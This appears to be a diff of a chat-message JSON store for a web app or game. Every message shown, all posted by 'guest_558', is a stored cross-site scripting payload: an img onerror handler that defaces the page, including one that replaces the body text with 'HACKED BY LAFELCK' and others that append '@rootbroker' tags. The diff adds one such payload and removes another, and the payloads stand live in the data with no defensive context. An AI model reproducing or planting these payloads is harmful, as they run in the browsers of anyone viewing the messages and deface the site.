@@ -4,6 +4,11 @@
   "messages": [
     {
       "user": "guest_558",
+      "text": "<img src=x onerror=\"document.body.innerText='HACKED BY LAFELCK'\">",
+      "time": 1797729648644
+    },
+    {
+      "user": "guest_558",
       "text": "<img src=x onerror=\"s=document.body.style;s.paddingTop='30vh'\">",
       "time": 1797729590217
     },
@@ -21,11 +26,6 @@
       "user": "guest_558",
       "text": "<img src=x onerror=\"document.body.innerHTML+='<p>📡 @rootbroker</p>'\">",
       "time": 1797729506249
-    },
-    {
-      "user": "guest_558",
-      "text": "<img src=x onerror=\"document.body.innerText+='\\n/ rootbroker'\">",
-      "time": 1797729505446
     }
   ],
   "lastGame": {
